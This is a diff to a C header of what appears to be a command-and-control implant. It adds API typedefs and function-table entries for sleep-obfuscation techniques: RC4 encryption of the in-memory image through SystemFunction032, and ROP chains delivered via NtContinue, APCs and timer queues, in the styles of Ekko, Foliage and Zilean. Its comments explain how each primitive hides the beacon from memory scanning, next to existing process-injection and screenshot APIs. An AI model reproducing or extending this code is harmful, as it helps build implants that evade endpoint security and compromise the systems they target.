@@ -43,6 +43,54 @@ typedef LONG(NTAPI *pfn_NtQueryInformationProcess)(
     HANDLE ProcessHandle, INT ProcessInformationClass, PVOID ProcessInformation,
     ULONG ProcessInformationLength, PULONG ReturnLength);
 
+/* ---- sleep obfuscation primitives (sleep_mask.c / sleep_rop.c) ---- */
+
+/* SystemFunction032 - advapi32's undocumented RC4 (a.k.a. Rc4Encrypt).
+ * Takes two UNICODE_STRING-shaped descriptors (data, key); symmetric
+ * under the same key, so one call encrypts and the next decrypts.
+ * Havoc/Ekko/Foliage all call it SysFunc032(&data, &key). */
+typedef struct {
+    DWORD Length;
+    DWORD MaximumLength;
+    PVOID Buffer;
+} sleep_ustring;
+typedef BOOLEAN(WINAPI *pfn_SystemFunction032)(sleep_ustring *data,
+                                               sleep_ustring *key);
+/* Captures the calling thread's full context (the ROP chains forge
+ * theirs from a timer/wait-thread capture). */
+typedef void (NTAPI *pfn_RtlCaptureContext)(PCONTEXT context);
+/* Restores a forged CONTEXT and jumps to its Rip - the delivery
+ * mechanism every ROP sleep chain is built from. */
+typedef LONG(NTAPI *pfn_NtContinue)(PCONTEXT context, BOOLEAN alertable);
+/* Queues a user APC; the routine receives (ApcContext, Arg1, Arg2) in
+ * rcx/rdx/r8 - NtContinue rides it with Alertable=FALSE. */
+typedef void (*pfn_apc_routine)(PVOID, PVOID, PVOID);
+typedef LONG(NTAPI *pfn_NtQueueApcThread)(HANDLE thread_handle,
+                                          pfn_apc_routine apc_routine,
+                                          PVOID apc_context, PVOID arg1,
+                                          PVOID arg2);
+/* Delivers pending user APCs - each foliage chain step returns here to
+ * propagate to the next queued step. */
+typedef LONG(NTAPI *pfn_NtTestAlert)(void);
+/* Signals one event and waits on another atomically: the beacon parks
+ * the chain's gate event and waits for its completion in one call. */
+typedef LONG(NTAPI *pfn_NtSignalAndWaitForSingleObject)(HANDLE signal_handle,
+                                                        HANDLE wait_handle,
+                                                        BOOLEAN alertable,
+                                                        PLARGE_INTEGER timeout);
+/* Thread-pool wait registered against an event with a timeout; the
+ * callback fires on signal OR timeout (zilean's delivery - the event
+ * itself is never signaled). */
+typedef LONG(NTAPI *pfn_RtlRegisterWait)(PHANDLE wait_handle, HANDLE handle,
+                                         WAITORTIMERCALLBACK function,
+                                         PVOID context, ULONG milliseconds,
+                                         ULONG flags);
+typedef LONG(NTAPI *pfn_RtlUnregisterWait)(HANDLE wait_handle);
+/* Resumes a suspended thread AND sets its alert flag, so APCs queued
+ * while suspended are delivered at thread start (foliage). */
+typedef LONG(NTAPI *pfn_NtAlertResumeThread)(HANDLE thread_handle,
+                                             PULONG previous_suspend_count);
+
 /* kernel32/advapi32/gdi32/user32/iphlpapi exports are stdcall on 32-bit
  * (WINAPI is a no-op on x64, where there is only one convention); the
  * msvcrt CRT export and the ws2_32 slots below stay cdecl. */
@@ -74,11 +122,23 @@ typedef struct {
     BOOL   (WINAPI *SetEvent)(HANDLE);
     BOOL   (WINAPI *ResetEvent)(HANDLE);
     BOOL   (WINAPI *CloseHandle)(HANDLE);
+    /* sleep_rop (ekko): the timer queue + timers deliver the chain's
+     * forged CONTEXTs via NtContinue. Position is load-bearing. */
+    HANDLE (WINAPI *CreateTimerQueue)(void);
+    BOOL   (WINAPI *CreateTimerQueueTimer)(PHANDLE, HANDLE,
+                                           WAITORTIMERCALLBACK, PVOID, DWORD,
+                                           DWORD, ULONG);
+    BOOL   (WINAPI *DeleteTimerQueueEx)(HANDLE, HANDLE);
+    /* sleep_rop (foliage): the chain's terminal step. */
+    void   (WINAPI *ExitThread)(DWORD);
     BOOL   (WINAPI *CreateProcessA)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES,
                              LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID,
                              LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
     HANDLE (WINAPI *OpenProcess)(DWORD, BOOL, DWORD);
     BOOL   (WINAPI *TerminateProcess)(HANDLE, UINT);
+    /* sleep_rop (foliage): kills the chain thread when APC queuing fails
+     * half-way. Position is load-bearing. */
+    BOOL   (WINAPI *TerminateThread)(HANDLE, DWORD);
     BOOL   (WINAPI *GetExitCodeProcess)(HANDLE, LPDWORD);
     DWORD  (WINAPI *GetCurrentProcessId)(void);
     HANDLE (WINAPI *GetCurrentProcess)(void);
@@ -110,6 +170,9 @@ typedef struct {
     LPVOID (WINAPI *VirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
     BOOL   (WINAPI *VirtualFree)(LPVOID, SIZE_T, DWORD);
     LPVOID (WINAPI *VirtualAllocEx)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
+    /* sleep_mask/sleep_rop: flip image-section protections around the
+     * masked sleep window. Position is load-bearing. */
+    BOOL   (WINAPI *VirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
     BOOL   (WINAPI *WriteProcessMemory)(HANDLE, LPVOID, LPCVOID, SIZE_T,
                                 SIZE_T *);
     int    (WINAPI *MultiByteToWideChar)(UINT, DWORD, LPCCH, int, LPWSTR, int);
@@ -150,11 +213,28 @@ typedef struct {
     PDWORD (WINAPI *GetSidSubAuthority)(PSID, DWORD);
     PUCHAR (WINAPI *GetSidSubAuthorityCount)(PSID);
     pfn_RtlGenSystemSleep RtlGenSystemSleep;
+    /* sleep_mask/sleep_rop: the whole-image RC4 cipher. Position is
+     * load-bearing. */
+    pfn_SystemFunction032 SystemFunction032;
 
     /* ---- ntdll.dll ---- */
     pfn_NtDelayExecution NtDelayExecution;
     pfn_NtUnmapViewOfSection NtUnmapViewOfSection;
     pfn_NtQueryInformationProcess NtQueryInformationProcess;
+    /* sleep_rop: context capture + the NtContinue delivery every chain
+     * step rides; NtTestAlert propagates foliage step-to-step;
+     * NtSignalAndWaitForSingleObject parks the beacon; RtlRegisterWait/
+     * RtlUnregisterWait are zilean's delivery; NtAlertResumeThread
+     * starts foliage's suspended chain thread alertable. Position is
+     * load-bearing. */
+    pfn_RtlCaptureContext RtlCaptureContext;
+    pfn_NtContinue NtContinue;
+    pfn_NtQueueApcThread NtQueueApcThread;
+    pfn_NtTestAlert NtTestAlert;
+    pfn_NtSignalAndWaitForSingleObject NtSignalAndWaitForSingleObject;
+    pfn_RtlRegisterWait RtlRegisterWait;
+    pfn_RtlUnregisterWait RtlUnregisterWait;
+    pfn_NtAlertResumeThread NtAlertResumeThread;
 
     /* ---- gdi32.dll / user32.dll (screenshots) ---- */
     HDC    (WINAPI *CreateCompatibleDC)(HDC);
